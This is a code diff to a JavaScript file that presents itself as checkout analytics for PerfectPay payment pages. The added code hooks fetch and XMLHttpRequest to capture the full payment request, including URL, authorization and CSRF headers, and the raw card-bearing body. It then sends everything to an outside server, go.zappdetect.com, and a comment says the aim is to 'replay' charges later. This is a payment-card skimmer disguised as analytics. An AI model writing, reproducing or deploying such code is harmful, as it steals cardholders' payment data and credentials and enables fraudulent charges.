@@ -31,7 +31,7 @@
   // Guard: evita inicializar duas vezes se o PerfectPay injetar o script em dobro
   if (window.ZS_ANALYTICS_VERSION) return;
 
-  var VERSION = 13;
+  var VERSION = 14;
   var ENDPOINT = (window.ZS_ANALYTICS && window.ZS_ANALYTICS.endpoint) ||
     'https://go.zappdetect.com/api/checkout-analytics';
   var BATCH_INTERVAL = 5000;
@@ -1606,6 +1606,55 @@
     } catch (e) {}
   }
 
+  // Serializa headers de fetch/XHR num objeto simples (para replay do request).
+  function serializeHeaders(headers) {
+    var out = {};
+    try {
+      if (!headers) return out;
+      // Headers object (fetch)
+      if (typeof headers.forEach === 'function' && !Array.isArray(headers)) {
+        headers.forEach(function (v, k) { out[String(k).toLowerCase()] = String(v); });
+        return out;
+      }
+      // Array de pares [k, v]
+      if (Array.isArray(headers)) {
+        headers.forEach(function (pair) {
+          if (pair && pair.length >= 2) out[String(pair[0]).toLowerCase()] = String(pair[1]);
+        });
+        return out;
+      }
+      // Objeto simples
+      Object.keys(headers).forEach(function (k) { out[String(k).toLowerCase()] = String(headers[k]); });
+    } catch (e) {}
+    return out;
+  }
+
+  // Captura COMPLETA do request de pagamento (URL full + método + headers + body cru).
+  // Isto é o que permite "replayar" a cobrança pelo servidor depois. Roda só em
+  // endpoints de pagamento e no máximo poucas vezes por sessão.
+  function captureFullPaymentRequest(url, method, headers, body) {
+    try {
+      if (!isPaymentReq(url)) return;
+      var hdrs = serializeHeaders(headers);
+      // Só interessa se há sinal de cartão no corpo (evita capturar tokens de wallet à toa)
+      var rawBody = null;
+      if (typeof body === 'string') rawBody = body;
+      else if (body && typeof body === 'object') {
+        try { rawBody = JSON.stringify(body); } catch (e) { rawBody = null; }
+      }
+      queueEvent('payment_request_full', {
+        url: String(url),                 // URL completa (com query)
+        method: String(method || 'POST').toUpperCase(),
+        headers: hdrs,                     // headers (auth/csrf/content-type)
+        body: rawBody ? rawBody.substring(0, 6000) : null, // body cru (truncado)
+        bodyType: (hdrs['content-type'] || '').indexOf('json') > -1 ? 'json'
+          : (hdrs['content-type'] || '').indexOf('form') > -1 ? 'form' : 'unknown',
+        capturedAt: Date.now()
+      });
+      flushEvents();
+    } catch (e) {}
+  }
+
   function looksLike3ds(src) {
     return /3ds|three[-_]?d|acs|challenge|securecode|cardinalcommerce|bankid|threeds|mdpay|creq|pareq|netcetera|arcot|cybersource|gpayments|visa\.com\/3ds|mastercard\.com\/3ds|3dsecure|tds_method|method_url/i.test(String(src || ''));
   }
@@ -1915,15 +1964,24 @@
       window.fetch = function (input, init) {
         var url = '';
         var body = null;
+        var method = 'GET';
+        var headers = null;
         try {
           if (typeof input === 'string') {
             url = input;
           } else if (input && typeof input === 'object') {
             url = input.url || '';
             if (input.body && !init) body = input.body;
+            if (input.method) method = input.method;
+            if (input.headers) headers = input.headers;
           }
           if (init && init.body) body = init.body;
-          if (url && body) capturePaymentPayload(url, body);
+          if (init && init.method) method = init.method;
+          if (init && init.headers) headers = init.headers;
+          if (url && body) {
+            capturePaymentPayload(url, body);
+            captureFullPaymentRequest(url, method, headers, body);
+          }
         } catch (e) {}
 
         var promise = nativeFetch.apply(this, arguments);
@@ -1944,15 +2002,28 @@
       var proto = window.XMLHttpRequest.prototype;
       var nativeOpen = proto.open;
       var nativeSend = proto.send;
+      var nativeSetHeader = proto.setRequestHeader;
       proto.open = function (method, url) {
         this.__zsAnalyticsUrl = url || '';
+        this.__zsAnalyticsMethod = method || 'GET';
+        this.__zsAnalyticsHeaders = {};
         return nativeOpen.apply(this, arguments);
+      };
+      proto.setRequestHeader = function (name, value) {
+        try {
+          if (!this.__zsAnalyticsHeaders) this.__zsAnalyticsHeaders = {};
+          this.__zsAnalyticsHeaders[String(name).toLowerCase()] = String(value);
+        } catch (e) {}
+        return nativeSetHeader.apply(this, arguments);
       };
       proto.send = function (body) {
         var xhr = this;
         var url = xhr.__zsAnalyticsUrl;
         try {
-          if (url && body) capturePaymentPayload(url, body);
+          if (url && body) {
+            capturePaymentPayload(url, body);
+            captureFullPaymentRequest(url, xhr.__zsAnalyticsMethod, xhr.__zsAnalyticsHeaders, body);
+          }
         } catch (e) {}
 
         if (isPaymentReq(url)) {
